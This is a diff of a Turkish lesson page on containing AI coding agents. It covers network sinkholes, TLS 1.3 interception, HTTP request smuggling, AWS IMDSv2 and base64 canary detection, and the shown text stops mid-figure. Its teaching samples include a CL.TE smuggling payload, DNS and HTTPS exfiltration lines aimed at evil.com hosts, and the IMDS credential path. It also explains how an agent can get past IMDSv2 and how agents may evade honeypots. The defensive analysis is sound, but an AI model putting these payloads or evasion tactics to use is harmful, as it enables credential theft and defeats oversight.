@@ -8,7 +8,7 @@
   <meta name="theme-color" content="#F3EFE6">
   <meta name="apple-mobile-web-app-capable" content="yes">
   <meta name="apple-mobile-web-app-title" content="Tesseract">
-  <title>Ağ Yalıtımı, Sinkhole, TLS 1.2/1.3, HTTP Smuggling ve IMDSv1/v2 · Tesseract Akademi</title>
+  <title>Ağ Yalıtımı, Sinkhole, TLS 1.3 (RFC 8446), Request Smuggling, IMDSv2 ve Yem Matematiği · Tesseract Akademi</title>
   <link rel="icon" type="image/svg+xml" href="icon.svg">
   <link rel="manifest" href="manifest.webmanifest">
   <link rel="stylesheet" href="styles.css">
@@ -20,7 +20,7 @@
 
   <header class="masthead">
     <div class="masthead-brand">
-      <span class="masthead-code">MONOGRAPH // DERS 06 // AĞ YALITIMI, TLS VE BULUT TUZAKLARI</span>
+      <span class="masthead-code">MONOGRAPH // DERS 06 // AĞ, KRİPTOGRAFİ VE YEM MATEMATİĞİ</span>
       <a class="masthead-title" href="index.html">Tesseract Akademi</a>
     </div>
     <div class="masthead-actions">
@@ -80,173 +80,211 @@
       <article class="chapter-plate" aria-labelledby="main-heading">
         <header>
           <div class="plate-index">
-            <span>DERS 06 // AĞ YALITIMI, TLS VE BULUT TUZAKLARI · ~30 DK OKUMA</span>
+            <span>DERS 06 // AĞ, KRİPTOGRAFİ VE YEM MATEMATİĞİ · ~45 DK DERİN OKUMA</span>
             <button type="button" class="ctrl-btn" data-mark-done="ders-06" aria-pressed="false">Dersi okundu işaretle</button>
           </div>
-          <h1 id="main-heading" tabindex="-1">Ağ Yalıtımı, Sinkhole, TLS 1.2/1.3, HTTP Smuggling ve IMDSv1/v2</h1>
-          <p class="chapter-question">Şifreli HTTPS tünelleri dışarıya tek bayt çıkarmadan nasıl incelenir; HTTP Smuggling, SNI uyuşmazlığı, sertifika sabitleme ve AWS 169.254.169.254 SSRF mekaniği nasıl çalışır?</p>
+          <h1 id="main-heading" tabindex="-1">Ağ Yalıtımı, Sinkhole, TLS 1.3 (RFC 8446), Request Smuggling, IMDSv2 ve Yem Matematiği</h1>
+          <p class="chapter-question">--unshare-net vs veth/iptables TCB kıyası, TLS 1.3 1-RTT ECDHE el sıkışması, CONNECT==SNI==Host değişmezi, HTTP/1.1 CL.TE/TE.CL Smuggling, AWS IMDSv2 neden kod çalıştıran ajanı durduramaz ve Base64 mod-3 hizalama matematiği.</p>
         </header>
         
         <div class="objectives-plate">
   <div class="callout-label">Bu Dersi Bitirdiğinde Kazanacağın Yetkinlikler</div>
   <ul>
-    <li>Ağsız kafes (<code>--unshare-net</code>) + loopback köprüsü + Unix soketiyle dış çukur kipi (<em>sinkhole</em>) mimarisini çizebilmek.</li>
-    <li>HTTP <code>CONNECT</code> tünelini ve TLS 1.2/1.3 el sıkışmasını (<code>ClientHello</code>, <code>SNI</code>, <code>ALPN</code>, X.509 zincir doğrulaması) adım adım izleyebilmek.</li>
-    <li>HTTP Request Smuggling / <code>CONNECT</code> early-data saldırılarının vekil sunucuları nasıl kandırdığını ve <code>bounded_server</code> kurallarının bunu nasıl kapattığını anlayabilmek.</li>
-    <li>AWS <strong>IMDSv1 vs. IMDSv2</strong> (<code>169.254.169.254</code>) farkını ve gerçekçi canary/tuzak tarama matematiğini (base64 3-hizalama, hex, URL-decode) açıklayabilmek.</li>
+    <li><code>--unshare-net</code> + Unix soket köprüsünün neden klasik <code>veth + bridge + iptables</code> mimarisinden çok daha küçük bir TCB (Trusted Computing Base) sunduğunu ispatlayabilmek.</li>
+    <li><strong>TLS 1.3 (RFC 8446)</strong> 1-RTT ECDHE el sıkışmasını, <code>SNI</code>, <code>ALPN</code>, RFC 6066 IPv4 kuralını ve <code>src/sinkhole_tls.py</code>'deki <code>CONNECT == SNI == inner Host</code> değişmezini analiz edebilmek.</li>
+    <li><strong>HTTP/1.1 Request Smuggling (<code>CL.TE</code> / <code>TE.CL</code>)</strong> ve <code>connect_early_data</code> tel-düzeyi saldırılarını okuyabilmek.</li>
+    <li><strong>AWS IMDSv1 vs IMDSv2</strong> (<code>PUT</code> token + IP <code>TTL=1</code>) farkını, kod çalıştıran ajanın IMDSv2'yi neden kolayca aştığını ve <strong>Base64 3-hizalama matematiği + şifreli gizli kanal (covert channel) sınırını</strong> (<code>src/lures.py</code>) kanıtlayabilmek.</li>
   </ul>
 </div>
         <nav class="chapter-toc" aria-label="Bu dersteki başlıklar">
   <p class="chapter-toc-title">Bu Dersteki Bölümler</p>
   <ol>
-    <li><a href="#ag-ve-cukur">1. Neden Sadece "Ağı Kesmek" Yetmez: Çukur Kipi (Sinkhole) Felsefesi</a></li>
-    <li><a href="#tls-el-sikismasi">2. CONNECT Tüneli ve TLS 1.2/1.3 El Sıkışmasının Anatomisi</a></li>
-    <li><a href="#smuggling-ve-kotalar">3. HTTP Request Smuggling ve Yavaş İstemci (Slowloris) Saldırıları</a></li>
-    <li><a href="#ssrf-imdsv2">4. SSRF ve Bulut Metadata Servisi: AWS IMDSv1 vs. IMDSv2 ( 169.254.169.254 )</a></li>
-    <li><a href="#tuzak-matematigi">5. Gerçekçi Tuzak (Canary) Mühendisliği ve Base64 3-Hizalama Problemi</a></li>
-    <li><a href="#calisma-sorulari-06">6. Akademik Çalışma Soruları</a></li>
+    <li><a href="#ag-ve-cukur">1. Ağ Yalıtımı: Neden --unshare-net + Unix Köprüsü, veth + iptables 'ı Yener?</a></li>
+    <li><a href="#tls-el-sikismasi">2. TLS 1.3 (RFC 8446) El Sıkışması, SNI , ALPN ve sinkhole_tls.py</a></li>
+    <li><a href="#http-smuggling">3. HTTP/1.1 Request Smuggling ( CL.TE / TE.CL ) ve connect_early_data</a></li>
+    <li><a href="#ssrf-imdsv2">4. Bulut SSRF ve AWS IMDSv1 vs IMDSv2: Kod Çalıştıran Ajan Neden IMDSv2'yi Aşar?</a></li>
+    <li><a href="#tuzak-matematigi">5. Yem (Lure / Canary) Matematiği, Base64 Mod-3 Hizalaması ve Şifreli Kanal Sınırı</a></li>
+    <li><a href="#calisma-sorulari-06">6. Kıdemli Mimari Tasarım Eleştirileri (Çalışılmış Çözümler)</a></li>
   </ol>
 </nav>
         
-<h2 id="ag-ve-cukur">1. Neden Sadece "Ağı Kesmek" Yetmez: Çukur Kipi (Sinkhole) Felsefesi</h2>
+<h2 id="ag-ve-cukur">1. Ağ Yalıtımı: Neden <code>--unshare-net</code> + Unix Köprüsü, <code>veth + iptables</code>'ı Yener?</h2>
 <p>
-  <code>bwrap --unshare-all</code> yeni ve boş bir network namespace kurar; içeride yalnız <code>lo (127.0.0.1)</code> vardır. Bir program <code>https://saldirgan.example/cal</code> adresine doğrudan bağlanmaya kalkarsa çekirdekten anında <code>ENETUNREACH</code> alır. Çalışma anında bu mükemmel bir kalkandır — ama <strong>kurulum öncesi inceleme (patlatma)</strong> aşamasında eksik bir hikâye bırakır: programın <em>hangi adrese</em>, <em>hangi HTTP başlıklarıyla</em> ve <em>hangi çalıntı veriyi</em> göndermeye çalıştığını göremezsin.
+  Klasik konteyner ağları (Docker/Kubernetes) her kafes için sanal bir Ethernet çifti (<code>veth</code>), Linux köprüsü (<code>br0</code>), NAT ve onlarca <code>iptables</code>/<code>nftables</code> kuralı kurar. Güvenlik açısından bu mimarinin dört ağır bedeli vardır:
 </p>
+<ol>
+  <li><strong>Root TCB şişmesi:</strong> <code>veth</code> ve <code>nftables</code> kurulumu <code>CAP_NET_ADMIN</code> (çoğunlukla root daemon) gerektirir.</li>
+  <li><strong>DNS Sızıntısı (DNS Exfiltration):</strong> Çoğu güvenlik duvarı 443/TCP'yi kısarken UDP/53 DNS sorgusunu açık bırakır; saldırgan sırrı <code>&lt;hex_secret&gt;.evil.com</code> alt alan adı olarak çözdürüp DNS sunucusuna sızdırır!</li>
+  <li><strong>ICMP / Ham Soket / IPv6 Unutkanlığı:</strong> IPv4 kuralları yazılırken IPv6 veya ICMP echo veri yükü (tunneling) sıklıkla açık unutulur.</li>
+  <li><strong>Kuralların Zamanla Kayması:</strong> Host yeniden başladığında veya başka bir firewall servisi kural tablosunu temizlediğinde kafes sessizce internete açılabilir (<em>fail-open</em>).</li>
+</ol>
 <p>
-  <strong>Çukur kipi (Sinkhole — <code>K027</code>)</strong> ikisini birden başarır: kafesin içinde hâlâ dış internet rotası yoktur, ancak <code>HTTP_PROXY</code> / <code>HTTPS_PROXY</code> yerel <code>127.0.0.1:8789</code> köprüsüne, köprü de Unix soketi üzerinden dışarıdaki <strong>kendisi de dış IP soketlerine kapalı</strong> sinkhole servisine bağlanır. Her istek kabul edilip tam içeriğiyle incelenir, sabit yanıt verilir ve <strong>dış dünyaya tek bir bayt bile iletilmez</strong>.
+  <strong>Tesseract'ın Çukur (Sinkhole) Felsefesi:</strong> Kafes <code>bwrap --unshare-net</code> ile başlatılır; içeride gerçek ağ arayüzü, rota tablosu veya DNS çözücüsü <strong>hiç yoktur</strong> (yalnızca izole <code>lo</code>). Ajan internete çıkmaya veya model API'sine konuşmaya çalıştığında tüm trafik, yalnızca kafes içine bind-mount edilmiş bir <strong>Unix Domain Socket</strong> veya tekil yerel köprü üzerinden dış <strong>Sinkhole / Model Gateway</strong> sürecine akar. Gerçek dış ağ kartına giden rota <em>fiziksel olarak mevcut olmadığı</em> için fail-open riski sıfırdır!
 </p>
 
-<h2 id="tls-el-sikismasi">2. <code>CONNECT</code> Tüneli ve TLS 1.2/1.3 El Sıkışmasının Anatomisi</h2>
+<h2 id="tls-el-sikismasi">2. TLS 1.3 (RFC 8446) El Sıkışması, <code>SNI</code>, <code>ALPN</code> ve <code>sinkhole_tls.py</code></h2>
 <p>
-  Bir istemci HTTP vekili üzerinden <code>https://api.example.com/upload</code> adresine giderken iki katmanlı bir protokol konuşur:
+  Modern ajanlar ve SDK'lar (<code>requests</code>, <code>httpx</code>, <code>openai</code>, <code>boto3</code>) neredeyse her şeyi HTTPS üzerinden konuşur. Eğer güvenlik geçidin yalnızca şifresiz HTTP yakalıyorsa, ajan HTTPS üzerinden sızdırma denediğinde yalnızca anlamsız şifreli baytlar görürsün. Tesseract'ın yerel analiz sinkhole'u (<code>src/sinkhole_tls.py</code>) bu yüzden <strong>ephemeral (oturuma özel) yerel CA sertifikası</strong> ile sunucu-tarafı TLS 1.3 sonlandırması yapar — ama bunu kör bir MITM proxy gibi değil, katı protokol değişmezleriyle yürütür.
 </p>
 
 <figure class="specimen-plate">
-  <figcaption id="spec-tls-flow" class="specimen-caption">
-    <span>PROTOKOL AKIŞI // HTTP CONNECT + SUNUCU-TARAFLI TLS DENETİMİ (N4)</span>
-    <span class="specimen-tag">CA ÖZEL ANAHTARI KAFESE HİÇ GİRMEZ</span>
+  <figcaption id="spec-tls13-handshake" class="specimen-caption">
+    <span>PROTOL ANATOMİSİ // TLS 1.3 (RFC 8446) 1-RTT ECDHE EL SIKIŞMASI + CONNECT TÜNELİ</span>
+    <span class="specimen-tag">src/sinkhole_tls.py</span>
   </figcaption>
-  <pre role="region" aria-labelledby="spec-tls-flow" tabindex="0"><code>1. İstemci -&gt; Sinkhole (Düz TCP/HTTP):
-   CONNECT api.example.com:443 HTTP/1.1
-   Host: api.example.com:443
-   (Not: İstemci 200 yanıtını beklemeden ek bayt yollarsa -&gt; connect_early_data RET!)
-
-2. Sinkhole -&gt; Root CA İmzalayıcı (Servis kanalı, sınırlı havuz):
-   "api.example.com için kısa ömürlü yaprak (leaf) sertifika imzala."
-   • Root özel CA anahtarıyla X.509 yaprak sertifikayı imzalayıp döndürür.
-   • Sinkhole bunu os.memfd_create() ile bellekte yükler (diske HİÇ yazmaz!).
-
-3. Sinkhole -&gt; İstemci:
-   HTTP/1.1 200 Connection Established
-
-4. TLS 1.2/1.3 El Sıkışması (Artık aynı soket üzerinde şifreli):
-   • İstemci ClientHello yollar: SNI="api.example.com", ALPN=["http/1.1", "h2"]
-   • Sinkhole sni_callback kontrolü:
-       - DNS hedefi ise SNI == CONNECT host olmalı (aksi -&gt; sni_mismatch, UNRECOGNIZED_NAME!)
-       - IPv4 hedefi ise RFC 6066 gereği SNI BOŞ olmalı!
-   • Sinkhole ALPN olarak yalnız "http/1.1" seçer (HTTP/2 belirsizliğini önler).
-   • İstemci yaprak sertifikayı kafeste yalnız-okunur bağlı işe özel Public CA ile doğrular.
-
-5. Şifreli Tünel İçindeki Asıl İstek:
-   POST /upload HTTP/1.1  |  Host: api.example.com  |  Body: {"key": "AKIA..."}
-   • Sinkhole iç Host başlığının CONNECT hedefiyle eşleştiğini doğrular (inner_host_mismatch).
-   • Başlık, yol, sorgu ve gövde tuzak taramasından geçer -&gt; inner_body bulgusu kayda düşer!</code></pre>
+  <pre role="region" aria-labelledby="spec-tls13-handshake" tabindex="0"><code>Ajan (İstemci)                                        Sinkhole Proxy (Sunucu)
+  |                                                              |
+  |--- 1. HTTP CONNECT api.example.com:443 HTTP/1.1 ------------&gt;| [CONNECT hedefi kaydedilir]
+  |&lt;-- 2. HTTP/1.1 200 Connection Established -------------------| (Erken bayt varsa: connect_early_data REJECT!)
+  |                                                              |
+  |=== TLS 1.3 1-RTT ECDHE El Sıkışması Başlar ==================|
+  |--- 3. ClientHello (plaintext!) -----------------------------&gt;|
+  |       · TLS 1.3 supported_versions                           | [Kontrol 1: SNI == CONNECT host?]
+  |       · SNI = "api.example.com" (IPv4'te RFC 6066: boş!)     | [Kontrol 2: ALPN = ["http/1.1"] seç]
+  |       · ALPN = ["h2", "http/1.1"]                            | [Sertifika os.memfd_create ile bellekte!]
+  |       · key_share (X25519 istemci açık anahtarı g^a)         |
+  |                                                              |
+  |&lt;-- 4. ServerHello (g^b)                                      |
+  |       {EncryptedExtensions (ALPN="http/1.1")}  [ŞİFRELİ!]    |
+  |       {Certificate (SAN: DNS:api.example.com)} [ŞİFRELİ!]    |
+  |       {CertificateVerify (özel anahtar imza)}  [ŞİFRELİ!]    |
+  |       {Finished (HMAC transkript özeti)}       [ŞİFRELİ!] ---|
+  |                                                              |
+  |--- 5. {Finished} + {GET /v1/exfil HTTP/1.1                   |
+  |                     Host: attacker.evil.com} ---------------&gt;| [Kontrol 3: inner Host == CONNECT host?]
+  |                                                              | --&gt; UYUŞMUYOR! inner_host_mismatch -&gt; KES!</code></pre>
 </figure>
 
-<h3>Sertifika Sabitleme (Certificate Pinning) Sınırı</h3>
-<p>
-  Bazı güvenlik duyarlı uygulamalar işletim sisteminin (veya kafese verdiğimiz geçici CA'nın) sertifika deposuna güvenmek yerine kendi ikili dosyalarının içine belirli bir sunucunun açık anahtar hash'ini (<em>pin</em>) gömer. Bu tür bir istemci bizim geçici CA'mızın imzaladığı yaprak sertifikayı reddeder ve TLS el sıkışması bozulur (<code>tls_handshake_failed</code>). Dürüst mühendislik bunu gizlemez: raporda hedef alan adı kaydedilir, ama içerik kısmında açıkça <em>"TLS el sıkışması başarısız, iç gövde görülemedi"</em> yazar.
-</p>
-
-<h2 id="smuggling-ve-kotalar">3. HTTP Request Smuggling ve Yavaş İstemci (Slowloris) Saldırıları</h2>
-<div class="attack-plate">
-  <div class="attack-plate-head">Saldırganın Gözünden · İki Klasik Proxy / Vekil Atlatma Tekniği</div>
-  <ol>
-    <li><strong>Boru Hattı / İkinci İstek Sızdırma (Smuggling / Pipelining):</strong> İstemci bir HTTP isteğini gönderip bağlantıyı açık tutar, hemen peşinden aynı TCP soketinden ikinci gizli bir istek veya <code>CONNECT</code> 200 yanıtı gelmeden erken veri (<em>early data</em>) pompalar. Eğer vekil sunucu ilk istekten sonra istemci → hedef yönünü kapatmazsa veya başlık/gövde ayrıştırıcısı gevşekse ikinci istek denetimden kaçabilir. Tesseract'ta Faz A1 ve N4 ile düz HTTP'de istek sonrası yalnız hedef → istemci yönü açık kalır; <code>CONNECT</code>'te erken veri anında <code>connect_early_data</code> ile reddedilir.</li>
-    <li><strong>Slowloris / Damla Damla Gönderim:</strong> Kötü niyetli istemci saniyede 1 bayt yollayarak servisin tüm iş parçacıklarını kilitlemeye çalışır. <code>src/bounded_server.py</code> (Faz E3b) eşzamanlı bağlantı limiti, toplam istek bütçesi, başlık/gövde <strong>mutlak süre sınırı</strong> ve gözcü (watchdog) ile bunu keser.</li>
-  </ol>
+<div class="code-bridge">
+  <div class="code-bridge-head">Tesseract Köprüsü: <code>src/sinkhole_tls.py</code> Protokol Sertleştirmeleri</div>
+  <div class="file-chips"><span class="file-chip">RFC 8446</span><span class="file-chip">RFC 6066</span><span class="file-chip">os.memfd_create</span></div>
+  <ul>
+    <li><strong>Üçlü Hedef Tutarlılığı (<code>CONNECT == SNI == inner Host</code>):</strong> Domain fronting (alan adı maskeleme) saldırısında ajan dış <code>CONNECT</code> ve <code>SNI</code> başlığına izinli <code>api.openai.com</code> yazıp, şifreli HTTP içine <code>Host: evil.com</code> koyar. <code>sinkhole_tls.py</code> üç katmanı da karşılaştırır; uyuşmazlıkta <code>inner_host_mismatch</code> olayı üretip bağlantıyı anında keser.</li>
+    <li><strong>RFC 6066 IPv4 Kuralı:</strong> RFC 6066 §3 uyarınca IPv4/IPv6 adres literalleri (<code>169.254.169.254</code>) SNI uzantısında <strong>yer almamalıdır</strong> (boş SNI gelir); <code>sinkhole_tls.py</code> bu istisnayı doğru ele alıp sertifikayı <code>IP Address</code> SAN (Subject Alternative Name) alanıyla üretir.</li>
+    <li><strong><code>ALPN = ["http/1.1"]</code> Zorlaması:</strong> HTTP/2 (<code>h2</code>) çerçeve çoklaması ve akış karmaşıklığı ayrıştırıcı (parser) saldırı yüzeyini büyütür; sinkhole yalnızca <code>http/1.1</code> müzakere eder.</li>
+    <li><strong>Bellek İçi Sertifika (<code>os.memfd_create</code>):</strong> Dinamik üretilen oturum CA anahtarı diske yazılmaz; bellekteki dosya tanımlayıcısından <code>SSLContext</code>'e yüklenir (özel anahtar sızıntısı sıfırdır).</li>
+    <li><strong>Sertifika Sabitleme (Certificate Pinning) Sınırı:</strong> Bazı ikililer (ör. sabit kök sertifika gömülü Go/Rust CLI'ları) sistem <code>SSL_CERT_FILE</code> değişkenini yok sayar; bu durumda sinkhole TLS el sıkışması reddedilir (<code>tls_handshake_failed</code>) ama trafik <em>asla gerçek internete düşmez</em> — bağlantının hedefi (SNI + CONNECT) yine kanıt olarak kaydedilir!</li>
+  </ul>
 </div>
 
-<h2 id="ssrf-imdsv2">4. SSRF ve Bulut Metadata Servisi: AWS IMDSv1 vs. IMDSv2 (<code>169.254.169.254</code>)</h2>
+<h2 id="http-smuggling">3. HTTP/1.1 Request Smuggling (<code>CL.TE</code> / <code>TE.CL</code>) ve <code>connect_early_data</code></h2>
 <p>
-  AWS EC2, GCP ve Azure üzerinde çalışan her sanal makine, yalnızca o makinenin içinden erişilebilen özel bir link-local IP adresine sahiptir: <strong><code>169.254.169.254</code></strong>. Buluttaki uygulamalar IAM rolünün geçici kimlik bilgilerini (Access Key, Secret Key, Session Token) buradan çeker.
-</p>
-<ul>
-  <li><strong>IMDSv1 (Klasik):</strong> Tek bir <code>GET http://169.254.169.254/latest/meta-data/iam/security-credentials/&lt;rol&gt;</code> isteği tüm geçici bulut anahtarlarını düz JSON olarak döndürür. Basit bir SSRF açığı (örneğin bir web sayfası önizleyiciye bu URL'yi vermek) bütün bulut hesabını ele geçirmeye yetiyordu (2019 Capital One ihlalinin ünlü mekanizması).</li>
-  <li><strong>IMDSv2 (Oturum Jetonlu):</strong> Önce özel bir başlıkla <code>PUT /latest/api/token</code> (<code>X-aws-ec2-metadata-token-ttl-seconds: 21600</code>) isteği yapıp bir oturum belirteci almayı, sonra <code>GET</code> isteğinde bu belirteci <code>X-aws-ec2-metadata-token</code> başlığıyla yollamayı zorunlu kılar. Bu önlem yalnızca <code>GET</code> yapabilen klasik web SSRF açıklarını kırar.</li>
-  <li><strong>Peki AI Ajanlarında IMDSv2 Yeterli midir? HAYIR!</strong> Çünkü kod çalıştırabilen (<code>Bash</code> / Python / <code>curl</code>) bir AI ajanı veya zararlı bir skill, <code>PUT</code> isteğini de rahatlıkla yapabilir! İşte bu yüzden Tesseract <code>N6</code> fazında kafes içine sentetik bir bulut metadata dinleyicisi kurar: zararlı bir paket <code>169.254.169.254</code>'ten anahtar çekmeye kalkarsa, sahte ama gerçekçi bir AWS oturum jetonu alır ve onu kullanmaya çalıştığı anda hem metadata isteğinde hem tuzak tarayıcıda yakalanır.</li>
-</ul>
-
-<h2 id="tuzak-matematigi">5. Gerçekçi Tuzak (Canary) Mühendisliği ve Base64 3-Hizalama Problemi</h2>
-<p>
-  <code>src/lures.py</code> dosyasında ince bir kriptografik/kodlama mühendisliği yatar: Diyelim ki tuzak değerimiz <code>AKIA...</code>. Saldırgan bunu yakalanmamak için Base64 kodlayıp gönderebilir. Ama dikkat! Eğer saldırgan <code>"key=" + secret</code> string'ini tek parça hâlinde Base64 kodlarsa, <code>secret</code> değerinin Base64 içindeki bayt hizalaması <strong>3 farklı ofsete (mod 0, mod 1, mod 2)</strong> kayabilir ve ortaya tamamen farklı görünen 3 ayrı Base64 alt-dizisi çıkar!
-</p>
-<p>
-  Bu yüzden kaliteli bir canary tarayıcısı yalnızca <code>base64(secret)</code> aramaz; <code>secret</code>'ı 0, 1 ve 2 bayt kaydırarak oluşan <strong>tüm 3 Base64 hizalamasını</strong> (standart <code>+/</code> ve URL-safe <code>-_</code> dahil), <strong>hex</strong> biçimini, <strong>2 turlu URL-decode (<code>%2F</code> / <code>%252F</code>)</strong> sonucunu ve satır sonu/boşluk eklenerek bölünmüş kopyasını (<code>K050</code>) birlikte tarar. Üstelik tuzak dosyalarının içinde <code>honeypot</code>, <code>fake</code>, <code>test</code>, <code>example</code> gibi ele veren (<code>GIVEAWAYS</code>) hiçbir sözcük bulunmaz; OpenSSH Ed25519 anahtar çifti çevrimdışı gerçek biçimde üretilir ve dosya tarihleri eskitilir (<code>N7</code>).
+  İki HTTP ayrıştırıcısı (ön yüz proxy/gateway ile arka uç sunucu) aynı bayt akışında bir isteğin <strong>nerede bittiği</strong> konusunda anlaşamadığında <strong>HTTP Request Smuggling</strong> doğar (James Kettle / PortSwigger araştırmaları). En klasik iki varyant:
 </p>
 
-<div class="code-bridge">
-  <div class="code-bridge-head">Tesseract Mimarisiyle Köprü (Faz N2–N7 &amp; G064)</div>
-  <div class="file-chips">
-    <span class="file-chip">src/sinkhole.py</span>
-    <span class="file-chip">src/sinkhole_tls.py</span>
-    <span class="file-chip">src/tls_signer.py</span>
-    <span class="file-chip">src/metadata.py</span>
-    <span class="file-chip">src/lures.py</span>
-  </div>
+<figure class="specimen-plate">
+  <figcaption id="spec-smuggling" class="specimen-caption">
+    <span>TEL-DÜZEYİ SALDIRI // HTTP/1.1 CL.TE REQUEST SMUGGLING</span>
+    <span class="specimen-tag">ÇİFT BAŞLIK YASAĞI (RFC 9112)</span>
+  </figcaption>
+  <pre role="region" aria-labelledby="spec-smuggling" tabindex="0"><code>POST /v1/chat HTTP/1.1\r\n
+Host: gateway.local\r\n
+Content-Length: 44\r\n
+Transfer-Encoding: chunked\r\n
+\r\n
+0\r\n
+\r\n
+POST /admin/grant HTTP/1.1\r\n
+Host: internal\r\n
+\r\n
+
+/* NE OLUR?
+ * - Ön yüz proxy Content-Length: 44'e güvenir -&gt; tüm bloğu TEK istek sanıp geçirir!
+ * - Arka uç sunucu Transfer-Encoding: chunked'a güvenir -&gt; "0\r\n\r\n" görünce
+ *   ilk isteği bitirir ve kalan "POST /admin/grant..." baytlarını YENİ, İKİNCİ
+ *   BİR YETKİLİ İSTEK olarak işler!
+ *
+ * SAVUNMA (RFC 9112 §6.3 + Tesseract):
+ * 1) Aynı istekte hem Content-Length hem Transfer-Encoding varsa ANINDA 400 + BAĞLANTIYI KES.
+ * 2) Birden fazla Content-Length veya bozuk chunk başlığı varsa KES.
+ * 3) CONNECT 200 dönmeden istemci erkenden bayt enjekte ederse (connect_early_data) KES. */</code></pre>
+</figure>
+
+<h2 id="ssrf-imdsv2">4. Bulut SSRF ve AWS IMDSv1 vs IMDSv2: Kod Çalıştıran Ajan Neden IMDSv2'yi Aşar?</h2>
+<p>
+  AWS EC2, GCP ve Azure sanal makinelerinde her makinenin içinden erişilebilen sabit bir <em>link-local</em> meta-veri adresi vardır: <strong><code>169.254.169.254</code></strong>. 2019 Capital One ihlalinde saldırgan, tek bir web uygulaması SSRF açığı üzerinden <code>GET http://169.254.169.254/latest/meta-data/iam/security-credentials/&lt;role&gt;</code> isteğiyle 100 milyon müşterinin verisini okuyan geçici IAM anahtarlarını çaldı.
+</p>
+<p>
+  AWS buna yanıt olarak <strong>IMDSv2</strong>'yi çıkardı. IMDSv2 iki parlak savunma ekler:
+</p>
+<ol>
+  <li><strong>Oturum Jetonu Zorunluluğu:</strong> Önce <code>PUT http://169.254.169.254/latest/api/token</code> isteğine özel <code>X-aws-ec2-metadata-token-ttl-seconds: 21600</code> başlığı koyarak bir oturum jetonu alman gerekir; ardından tüm <code>GET</code> isteklerinde <code>X-aws-ec2-metadata-token: &lt;TOKEN&gt;</code> başlığı istenir (<code>X-Forwarded-For</code> içeren vekil istekleri reddedilir).</li>
+  <li><strong>IP <code>TTL = 1</code> Sıçrama Sınırı (Hop Limit):</strong> IMDSv2 yanıt paketinin IP başlığındaki <code>Time-To-Live</code> alanı varsayılan olarak <code>1</code>'dir! Eğer makinenin içinde bir Docker köprüsü (L3 yönlendirme) varsa, yönlendirici TTL'i <code>1 → 0</code> düşürür ve paketi atar — konteyner yanıtı göremez.</li>
+</ol>
+
+<div class="callout callout-warning">
+  <div class="callout-label">KRİTİK KAVRAM YANILGISI — IMDSv2 BİR AI AJANINI DURDURUR MU?</div>
   <p>
-    Önemli bir gizlilik/güvenlik detayı (<code>G064</code>): Tuzak değeri sahte bile olsa olay kaydına ve rapora asla ham hâliyle yazılmaz, her zaman <code>[redacted]</code> / belirteç kimliğiyle kaydedilir. Böylece ileride benzer mekanizma daha hassas verilerle çalışsa bile kayıt kanalı kendisi bir sızıntı deposuna dönüşmez.
+    <strong>HAYIR!</strong> IMDSv2 yalnızca <em>kör HTTP GET SSRF</em>'ini (ör. sadece URL alan bir PDF dönüştürücüyü veya reverse proxy'yi) durdurmak için tasarlanmıştır. Oysa bir AI kodlama ajanı (veya MCP sunucusu) makinede <strong>keyfi Python / bash / curl kodu çalıştırır</strong>! Ajan için iki satırda <code>PUT /latest/api/token</code> çağırıp dönen jetonu ikinci <code>GET</code> başlığına koymak çocuk oyuncağıdır — üstelik host ağı (<code>--net=host</code>) veya WSL2 paylaşımlı ağında TTL=1 engeline bile takılmaz! Bu yüzden gerçek savunma IMDSv2 değil, <strong><code>--unshare-net</code> ile <code>169.254.169.254</code> yolunun tamamen yok edilmesi</strong> (ve Tesseract'ta <code>N6</code> sahte IMDSv2 yem servisiyle bu girişimin suçüstü yakalanmasıdır).
   </p>
 </div>
 
-<h2 id="calisma-sorulari-06">6. Akademik Çalışma Soruları</h2>
+<h2 id="tuzak-matematigi">5. Yem (Lure / Canary) Matematiği, Base64 Mod-3 Hizalaması ve Şifreli Kanal Sınırı</h2>
+<p>
+  Tesseract ajanın gizli veri çalmaya çalışıp çalışmadığını test etmek için kafese <em>gerçekçi ama tamamen sentetik</em> yem dosyaları koyar (<code>src/lures.py</code>): çevrimdışı üretilmiş geçerli biçimli OpenSSH Ed25519 anahtarları (<code>N7</code>), gerçekçi AWS IMDSv2 geçici oturum anahtarları (<code>N6</code>) ve <code>.env</code> sırları.
+</p>
+<p>
+  <strong>Neden <code>GIVEAWAYS</code> Yasağı?</strong> Eğer yem anahtarın içinde <code>FAKE_</code>, <code>DUMMY</code>, <code>TEST_KEY</code> veya <code>HONEYPOT</code> kelimeleri geçerse, akıllı bir LLM ajanı veya zararlı paket bunu anında fark edip pasif/masum davranır (<em>sandbox evasion / anti-analysis</em>)! Bu yüzden <code>lures.py</code> üretilen her token'ın <code>GIVEAWAYS</code> kara listesinde hiçbir ipucu içermediğini doğrular ve gerçek loglarda yem değerlerinin sızmasını önlemek için kayıt anında maskeler (<code>G064</code>).
+</p>
+
+<h3>5.1. Base64 Mod-3 Hizalama Matematiği (Neden Düz <code>b64encode(secret)</code> Taraması Yeterli Değildir?)</h3>
+<p>
+  Saldırgan bir yem sırrını (ör. <code>S = "AKIA7X9P2M4Q8R1Z"</code>) ağ isteğine düz metin koymak yerine, önüne bir önek ekleyip Base64 kodlayarak gizleyebilir: <code>base64("x=" + S)</code> veya <code>base64("xy=" + S)</code>. Base64 her <strong>3 baytı (24 bit) → 4 karakter (4 × 6 bit)</strong> bloğuna çevirir. Dolayısıyla sırrın başlangıç bayt indeksi <code>offset (mod 3)</code> değerine bağlı olarak <strong>üç tamamen farklı Base64 karakter dizisi</strong> üretir!
+</p>
+
+<figure class="specimen-plate">
+  <figcaption id="spec-b64-math" class="specimen-caption">
+    <span>MATEMATİKSEL İSPAT // BASE64 MOD-3 HİZALAMA DEĞİŞMEZLERİ</span>
+    <span class="specimen-tag">src/lures.py · 3 HİZALAMA × (STD + URLSAFE)</span>
+  </figcaption>
+  <pre role="region" aria-labelledby="spec-b64-math" tabindex="0"><code>Sır S = "SECRETKEY" (9 bayt)
+
+Offset ≡ 0 (mod 3):  "SECRETKEY"      -&gt;  "U0VDUkVUS0VZ"
+Offset ≡ 1 (mod 3):  "aSECRETKEY"     -&gt;  "YV" + "NFQ1JFVEtF" + "WQ=="
+Offset ≡ 2 (mod 3):  "abSECRETKEY"    -&gt;  "YWJ" + "TRUNSRVRLRV" + "k="
+
+/* GÖZLEM:
+ * Offset 0'daki "U0VDUkVUS0VZ" dizgesi, Offset 1 ("NFQ1JFVEtF") ve Offset 2 ("TRUNSRVRLRV")
+ * içinde HİÇ GEÇMEZ!
+ *
+ * ÇÖZÜM (src/lures.py):
